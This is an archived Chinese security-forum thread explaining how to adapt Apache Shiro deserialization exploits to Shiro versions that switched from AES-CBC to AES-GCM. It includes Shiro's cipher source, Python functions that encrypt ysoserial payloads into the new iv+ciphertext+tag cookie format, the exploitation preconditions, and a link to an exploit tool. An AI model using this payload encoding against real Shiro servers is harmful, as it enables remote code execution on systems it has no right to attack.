@@ -1,0 +1,81 @@
+<!doctype html><html lang="zh-CN"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="referrer" content="no-referrer"><meta http-equiv="Content-Security-Policy" content="default-src 'none'; img-src 'self' file:; style-src 'self' 'unsafe-inline'; script-src 'self'; base-uri 'none'; form-action 'self' file:">
+<title>AES-GCM加密模式的Shiro反序列化利用 · ParrotSec 中文社区</title><link rel="icon" href="../../../uploads/default/original/1X/eb84ebb9b07176c8f852466e6c8b17a1e4495f96.png"><link rel="stylesheet" href="../../../style.css"><script src="../../../base.js"></script>
+</head><body><svg xmlns="http://www.w3.org/2000/svg" style="display:none">
+<symbol id="search" viewBox="0 0 24 24"><circle cx="10" cy="10" r="7.6"/><path d="m16 16 6 6"/></symbol>
+<symbol id="sun" viewBox="0 0 24 24"><circle cx="12" cy="12" r="5"/><path d="M12 1v3m0 16v3M1 12h3m16 0h3M4 4l2 2m12 12 2 2M4 20l2-2M18 6l2-2"/></symbol>
+<symbol id="moon" viewBox="0 0 24 24"><path d="M21 14.5A9.7 9.7 0 0 1 9.5 3 9.5 9.5 0 1 0 21 14.5Z"/></symbol>
+<symbol id="heart" viewBox="0 0 24 24"><path d="M12 21S2 14.6 2 8a5.4 5.4 0 0 1 10-2 5.4 5.4 0 0 1 10 2c0 6.6-10 13-10 13Z"/></symbol>
+<symbol id="reply" viewBox="0 0 24 24"><path d="M5 17a8 8 0 0 1-3-6c0-5 4-8 10-8s10 3.5 10 8-4 8-10 8q-1.5 0-3-.4L4 21Z"/></symbol>
+<symbol id="shuffle" viewBox="0 0 24 24"><path d="M2 5h3c6 0 7 14 13 14h4m-3-3 3 3-3 3M2 19h3c6 0 7-14 13-14h4m-3-3 3 3-3 3"/></symbol></svg><header class="top"><div class="wrap bar"><a class="brand" href="../../../archive.html"><img src="../../../uploads/default/original/1X/505ecd3c18e525c1e7c4433f0c0c98382d1ba53a.png" alt="">ParrotSec<span>中文社区</span></a>
+<form role="search" action="../../../archive.html"><svg aria-hidden="true"><use href="#search"/></svg><input name="q" type="search" aria-label="搜索主题、回复或作者" placeholder="搜索主题、回复或作者" autocomplete="off"></form><button class="mode" aria-label="切换到浅色"><svg aria-hidden="true"><use href="#sun"/></svg></button></div></header><main class="wrap thread"><nav class="crumbs"><a href="../../../archive.html">← 全部主题</a> / <a href="../../../archive.html?cat=7"><i class="dot" style="background:#6694ec"></i>渗透测试相关</a></nav><h1>AES-GCM加密模式的Shiro反序列化利用</h1>
+<div class="summary">2020-10-28　·　1 条回复　·　4,736 次浏览</div><article id="p1" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/1X/6acce86d65977cbbdea477b907e96f59d7641bc0.png" alt=""><a class="author" href="../../../archive.html?author=Akira">Akira</a><time class="stamp">2020-10-28 16:00</time><a href="#p1" class="number">#1</a></div><div class="text"><h1>加密方式变化</h1>
+<p>Shiro在1.4.2版本修复了Oracle Padding Attach漏洞，将加密方式从AES-CBC换成了AES-GCM，导致旧版利用工具发送的Payload在新版本Shiro上无法正常解密</p>
+<p>Shiro 的 AesCipherService 中定义了加密方式</p>
+<pre><code>public class AesCipherService extends DefaultBlockCipherService {
+    private static final String ALGORITHM_NAME = "AES";
+
+    public AesCipherService() {
+        super("AES");
+        this.setMode(OperationMode.GCM);
+        this.setStreamingMode(OperationMode.GCM);
+        this.setPaddingScheme(PaddingScheme.NONE);
+    }
+
+    protected AlgorithmParameterSpec createParameterSpec(byte[] iv, boolean streaming) {
+        return (AlgorithmParameterSpec)((!streaming || !OperationMode.GCM.name().equals(this.getStreamingModeName())) &amp;&amp; (streaming || !OperationMode.GCM.name().equals(this.getModeName())) ? super.createParameterSpec(iv, streaming) : new GCMParameterSpec(this.getKeySize(), iv));
+    }
+}
+</code></pre>
+<h1>加密脚本变更</h1>
+<p>AES-GCM 与 AES-CBC的区别在于AES-GCM 不需要对密文进行Padding，并且需要附加一段TAG在密文尾部作为签名校验</p>
+<p>旧版本加密：</p>
+<pre><code>def encode(p):
+    global key
+    BS   = AES.block_size
+    pad = lambda s: s + ((BS - len(s) % BS) * chr(BS - len(s) % BS)).encode()
+    print (pad(b"\x01\x01\x01"))
+    mode =  AES.MODE_CBC
+    iv   =  uuid.uuid4().bytes
+    encryptor = AES.new(base64.b64decode(key), mode, iv)
+    file_body=pad(base64.b64decode(p))
+    print (base64.b64decode(p))
+    base64_ciphertext = base64.b64encode(iv + encryptor.encrypt(file_body)) 
+    print (base64_ciphertext
+</code></pre>
+<p>新版本加密</p>
+<p>密文格式为随机生成的16位iv+密文+tag</p>
+<pre><code>def encode(p):
+    global key
+    BS   = AES.block_size
+    mode =  AES.MODE_GCM
+    iv   =  uuid.uuid4().bytes
+    encryptor = AES.new(base64.b64decode(key), mode, iv)
+    file_body=base64.b64decode(p)
+    enc,tag=encryptor.encrypt_and_digest(file_body)
+    base64_ciphertext = base64.b64encode(iv + enc+tag)
+    print("Encode_result:")
+    print(base64_ciphertext)
+    print("\n")
+    return base64_ciphertext
+</code></pre>
+<h1>利用条件</h1>
+<p>硬编码常见key/任意文件读取获取到key &amp;&amp; 存在可利用gadget</p>
+<h1>Exploit</h1>
+<p>支持了新版加密模式Shiro的漏洞利用，Key检测，使用指定加密方式加密编码Payload</p>
+<aside class="onebox">
+<header>
+
+<a href="https://github.com/Ares-X/shiro-exploit" rel="noopener noreferrer nofollow ugc">GitHub</a>
+</header>
+<article>
+
+<h3><a href="https://github.com/Ares-X/shiro-exploit" rel="noopener noreferrer nofollow ugc">Ares-X/shiro-exploit</a></h3>
+<p>Shiro反序列化利用工具，支持key爆破，配合ysoserial，生成回显Payload. Contribute to Ares-X/shiro-exploit development by creating an account on GitHub.</p>
+</article>
+
+<div></div>
+</aside>
+</div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>2</span></div></article><article id="p2" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/0/029a2f60775a5565f3649b4f5ffc07b1e70d0943.png" alt=""><a class="author" href="../../../archive.html?author=Doylee">Doylee</a><time class="stamp">2020-10-28 17:04</time><a href="#p2" class="number">#2</a></div><div class="text"><p>前排前排，围观大佬新帖</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span></div></article>
+<nav class="prevnext"><a href="../../../archive.html?cat=7">← 返回板块</a><a href="#p1">回到首帖 ↑</a></nav></main>
+<dialog aria-label="查看原图"><img alt=""><a target="_blank" rel="noopener">打开原图 ↗</a><button>关闭</button></dialog><footer class="wrap foot"><a href="../../../index.html">parrotsec-cn.org　·　2017 — 2026</a><a href="../../../all.html">主题总目</a><a href="https://github.com/ParrotSec-CN" rel="noopener noreferrer">GitHub ↗</a></footer></body></html>
